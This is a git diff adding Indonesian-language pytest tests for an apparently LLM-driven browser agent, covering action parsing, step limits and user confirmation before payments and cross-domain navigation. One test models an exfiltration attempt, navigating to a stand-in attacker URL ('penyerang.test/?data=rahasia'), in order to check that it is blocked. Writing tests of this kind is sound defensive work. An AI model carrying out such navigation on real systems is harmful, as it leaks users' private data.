@@ -1,6 +1,10 @@
+from types import SimpleNamespace
+
 import pytest
 
-from lyra import pengemudi
+from lyra import halaman, pengemudi
+from lyra.config import SetelanWeb
+from lyra.kejadian import Catatan
 
 
 def test_pisahkan_mengambil_tujuan():
@@ -121,3 +125,286 @@ def test_skema_bukan_http_selalu_ditanyakan():
     perlu dilihat pengguna."""
     assert pengemudi.lintas_domain("https://a.test", "javascript:alert(1)")
     assert pengemudi.lintas_domain("https://a.test", "file:///C:/rahasia.txt")
+
+
+# ---------- penguraian aksi ----------
+
+def test_urai_klik():
+    a = pengemudi.urai_aksi("[KLIK 3]")
+    assert (a.jenis, a.nomor) == ("klik", 3)
+
+
+def test_urai_ketik_dengan_enter():
+    a = pengemudi.urai_aksi("[KETIK 2 lagu anjing | ENTER]")
+    assert (a.jenis, a.nomor, a.teks, a.enter) == ("ketik", 2, "lagu anjing",
+                                                   True)
+
+
+def test_urai_ketik_tanpa_enter():
+    a = pengemudi.urai_aksi("[KETIK 2 lagu anjing]")
+    assert (a.teks, a.enter) == ("lagu anjing", False)
+
+
+def test_urai_pergi():
+    a = pengemudi.urai_aksi("[PERGI https://a.test/x]")
+    assert (a.jenis, a.teks) == ("pergi", "https://a.test/x")
+
+
+def test_urai_gulir_tanpa_arah_dianggap_bawah():
+    assert pengemudi.urai_aksi("[GULIR]").teks == "bawah"
+
+
+def test_urai_selesai_membawa_kalimat():
+    a = pengemudi.urai_aksi("[SELESAI videonya udah diputar]")
+    assert (a.jenis, a.teks) == ("selesai", "videonya udah diputar")
+
+
+def test_urai_mengambil_penanda_pertama_saja():
+    """Satu giliran satu langkah. Setelah aksi pertama penomorannya sudah
+    basi, jadi penanda kedua pasti menunjuk elemen yang salah."""
+    assert pengemudi.urai_aksi("[KLIK 1]\n[KLIK 2]").nomor == 1
+
+
+def test_urai_tahan_sampah_di_sekitar_penanda():
+    """Diverifikasi 2026-09-09: sesi tanpa tool MENGARANG teks menyerupai
+    pemanggilan tool sebelum menyerah. Pengurai yang menuntut jawaban bersih
+    akan gagal di halaman sungguhan."""
+    kotor = ('<function_calls><invoke name="read">x</invoke></function_calls>\n'
+             "Baik, aku klik yang pertama.\n[KLIK 1]\nSemoga benar.")
+    assert pengemudi.urai_aksi(kotor).nomor == 1
+
+
+def test_urai_jawaban_tanpa_penanda():
+    assert pengemudi.urai_aksi("Aku bingung nih") is None
+
+
+def test_urai_nomor_bukan_angka_ditolak():
+    assert pengemudi.urai_aksi("[KLIK tombol cari]") is None
+
+
+def test_urai_tidak_peka_huruf_besar_kecil():
+    assert pengemudi.urai_aksi("[klik 5]").nomor == 5
+
+
+# ---------- loop ----------
+
+class ChromePalsu:
+    def __init__(self, urutan):
+        """Daftar (elemen, url) per langkah; yang terakhir dipakai berulang."""
+        self._urutan = list(urutan)
+        self.aksi = []
+        self.dinyalakan = 0
+
+    async def nyalakan(self):
+        self.dinyalakan += 1
+
+    async def snapshot(self):
+        elemen, url = self._urutan[0]
+        if len(self._urutan) > 1:
+            self._urutan.pop(0)
+        blok, dipakai = halaman.susun(url, "Judul", elemen, "")
+        return blok, dipakai, url
+
+    async def klik(self, el):
+        self.aksi.append(("klik", el.get("label")))
+
+    async def ketik(self, el, teks, enter=False):
+        self.aksi.append(("ketik", teks, enter))
+
+    async def pergi(self, url):
+        self.aksi.append(("pergi", url))
+
+    async def gulir(self, arah):
+        self.aksi.append(("gulir", arah))
+
+    async def matikan(self):
+        self.aksi.append(("matikan", None))
+
+
+class OtakPengemudiPalsu:
+    def __init__(self, jawaban):
+        self._jawaban = list(jawaban)
+        self.diminta = []
+
+    async def nyalakan(self):
+        pass
+
+    async def jalankan(self, perintah, **_):
+        self.diminta.append(perintah)
+        teks = self._jawaban.pop(0) if self._jawaban else "[MENYERAH habis]"
+        return SimpleNamespace(ringkasan=teks, detail=teks)
+
+    async def matikan(self):
+        pass
+
+
+class TampilanTanyaPalsu:
+    def __init__(self, jawab=(True, "Diizinkan pengguna.")):
+        self._jawab = jawab
+        self.ditanya = []
+
+    async def tanya_klik(self, label, url):
+        self.ditanya.append(("klik", label, url))
+        return self._jawab
+
+    async def tanya_buka(self, url):
+        self.ditanya.append(("buka", url))
+        return self._jawab
+
+    async def set_kejadian(self, catatan):
+        pass
+
+
+def _el(label, x=1, y=1, jenis="tombol"):
+    return {"jenis": jenis, "label": label, "x": x, "y": y}
+
+
+def _buat(chrome_palsu, otak_palsu, **setelan):
+    return pengemudi.Pengemudi(SetelanWeb(**setelan),
+                               lambda: otak_palsu, lambda: chrome_palsu,
+                               jeda=0)
+
+
+async def test_loop_berhenti_saat_selesai():
+    c = ChromePalsu([([_el("Video A", jenis="tautan")], "https://a.test")])
+    o = OtakPengemudiPalsu(["[KLIK 1]", "[SELESAI videonya udah diputar]"])
+    kalimat = await _buat(c, o).kerjakan(None, "putar video",
+                                         TampilanTanyaPalsu(), Catatan())
+    assert kalimat == "videonya udah diputar"
+    assert ("klik", "Video A") in c.aksi
+
+
+async def test_batas_langkah_dihormati():
+    """Loop yang tersesat adalah loop yang paling boros."""
+    c = ChromePalsu([([_el("Lagi")], "https://a.test"),
+                     ([_el("Lagi2")], "https://a.test"),
+                     ([_el("Lagi3")], "https://a.test"),
+                     ([_el("Lagi4")], "https://a.test")])
+    o = OtakPengemudiPalsu(["[KLIK 1]"] * 50)
+    await _buat(c, o, langkah_maks=3).kerjakan(None, "klik terus",
+                                               TampilanTanyaPalsu(), Catatan())
+    assert len([a for a in c.aksi if a[0] == "klik"]) <= 3
+
+
+async def test_tombol_berbahaya_ditanyakan_dan_bisa_ditolak():
+    c = ChromePalsu([([_el("Bayar sekarang")], "https://toko.test")])
+    o = OtakPengemudiPalsu(["[KLIK 1]"])
+    t = TampilanTanyaPalsu(jawab=(False, "Ditolak pengguna."))
+    kalimat = await _buat(c, o).kerjakan(None, "bayar", t, Catatan())
+    assert t.ditanya[0][0] == "klik"
+    assert t.ditanya[0][1] == "Bayar sekarang"
+    assert not any(a[0] == "klik" for a in c.aksi)
+    assert "olak" in kalimat
+
+
+async def test_tombol_biasa_tidak_ditanyakan():
+    c = ChromePalsu([([_el("Berikutnya")], "https://a.test")])
+    o = OtakPengemudiPalsu(["[KLIK 1]", "[SELESAI sudah]"])
+    t = TampilanTanyaPalsu()
+    await _buat(c, o).kerjakan(None, "lanjut", t, Catatan())
+    assert t.ditanya == []
+
+
+async def test_pergi_lintas_domain_ditanyakan():
+    """Tanpa daftar putih domain, ini satu-satunya yang menahan data keluar."""
+    c = ChromePalsu([([], "https://mail.google.test/x")])
+    o = OtakPengemudiPalsu(["[PERGI https://penyerang.test/?data=rahasia]"])
+    t = TampilanTanyaPalsu(jawab=(False, "Ditolak pengguna."))
+    await _buat(c, o).kerjakan(None, "kirim data", t, Catatan())
+    assert t.ditanya[0] == ("buka", "https://penyerang.test/?data=rahasia")
+    assert not any(a[0] == "pergi" for a in c.aksi)
+
+
+async def test_pergi_domain_sama_tidak_ditanyakan():
+    c = ChromePalsu([([], "https://a.test/satu"), ([], "https://a.test/dua")])
+    o = OtakPengemudiPalsu(["[PERGI https://a.test/dua]", "[SELESAI sudah]"])
+    t = TampilanTanyaPalsu()
+    await _buat(c, o).kerjakan(None, "pindah halaman", t, Catatan())
+    assert t.ditanya == []
+    assert ("pergi", "https://a.test/dua") in c.aksi
+
+
+async def test_url_awal_selalu_dikonfirmasi():
+    c = ChromePalsu([([], "https://a.test")])
+    o = OtakPengemudiPalsu(["[SELESAI sudah]"])
+    t = TampilanTanyaPalsu()
+    await _buat(c, o).kerjakan("https://youtube.test/results?q=x", "putar",
+                               t, Catatan())
+    assert t.ditanya[0] == ("buka", "https://youtube.test/results?q=x")
+
+
+async def test_url_awal_ditolak_membatalkan_tugas():
+    c = ChromePalsu([([], "https://a.test")])
+    o = OtakPengemudiPalsu(["[SELESAI sudah]"])
+    t = TampilanTanyaPalsu(jawab=(False, "Ditolak pengguna."))
+    kalimat = await _buat(c, o).kerjakan("https://x.test", "putar", t,
+                                         Catatan())
+    assert c.aksi == []
+    assert o.diminta == []
+    assert "olak" in kalimat
+
+
+async def test_nomor_tidak_ada_tidak_melempar():
+    c = ChromePalsu([([_el("A")], "https://a.test")])
+    o = OtakPengemudiPalsu(["[KLIK 99]", "[MENYERAH bingung]"])
+    kalimat = await _buat(c, o).kerjakan(None, "apa saja",
+                                         TampilanTanyaPalsu(), Catatan())
+    assert kalimat == "bingung"
+    assert not any(a[0] == "klik" for a in c.aksi)
+
+
+async def test_snapshot_identik_berturut_menghentikan_loop():
+    """Aksi yang tidak mengubah apa pun tidak akan berbeda kalau diulang,
+    dan tiap pengulangan tetap membayar satu giliran claude."""
+    c = ChromePalsu([([_el("Mati")], "https://a.test")])
+    o = OtakPengemudiPalsu(["[GULIR bawah]"] * 10)
+    await _buat(c, o, langkah_maks=8).kerjakan(None, "gulir",
+                                               TampilanTanyaPalsu(), Catatan())
+    assert len([a for a in c.aksi if a[0] == "gulir"]) == 1
+
+
+async def test_isi_halaman_masuk_ke_prompt_pengemudi():
+    c = ChromePalsu([([_el("Video A", jenis="tautan")], "https://a.test")])
+    o = OtakPengemudiPalsu(["[SELESAI sudah]"])
+    await _buat(c, o).kerjakan(None, "lihat", TampilanTanyaPalsu(), Catatan())
+    assert "<data-web>" in o.diminta[0]
+    assert "Video A" in o.diminta[0]
+    assert "lihat" in o.diminta[0]
+
+
+async def test_jawaban_tanpa_penanda_tidak_menghentikan_loop():
+    """Model yang ngelantur satu giliran tidak boleh membatalkan tugas."""
+    c = ChromePalsu([([_el("A")], "https://a.test"),
+                     ([_el("B")], "https://b.test")])
+    o = OtakPengemudiPalsu(["Aku bingung nih", "[SELESAI akhirnya ketemu]"])
+    kalimat = await _buat(c, o).kerjakan(None, "cari", TampilanTanyaPalsu(),
+                                         Catatan())
+    assert kalimat == "akhirnya ketemu"
+
+
+async def test_selesai_tanpa_kalimat_tetap_mengucapkan_sesuatu():
+    c = ChromePalsu([([], "https://a.test")])
+    o = OtakPengemudiPalsu(["[SELESAI]"])
+    kalimat = await _buat(c, o).kerjakan(None, "apa saja",
+                                         TampilanTanyaPalsu(), Catatan())
+    assert kalimat.strip()
+
+
+async def test_chrome_dan_otak_dipakai_ulang_antar_tugas():
+    """Menyalakannya per perintah membuang detik yang terasa di alur suara."""
+    c = ChromePalsu([([], "https://a.test")])
+    o = OtakPengemudiPalsu(["[SELESAI satu]", "[SELESAI dua]"])
+    p = _buat(c, o)
+    await p.kerjakan(None, "tugas satu", TampilanTanyaPalsu(), Catatan())
+    await p.kerjakan(None, "tugas dua", TampilanTanyaPalsu(), Catatan())
+    assert c.dinyalakan == 2
+    assert len(o.diminta) == 2
+
+
+async def test_matikan_mematikan_chrome():
+    c = ChromePalsu([([], "https://a.test")])
+    o = OtakPengemudiPalsu(["[SELESAI sudah]"])
+    p = _buat(c, o)
+    await p.kerjakan(None, "apa saja", TampilanTanyaPalsu(), Catatan())
+    await p.matikan()
+    assert ("matikan", None) in c.aksi
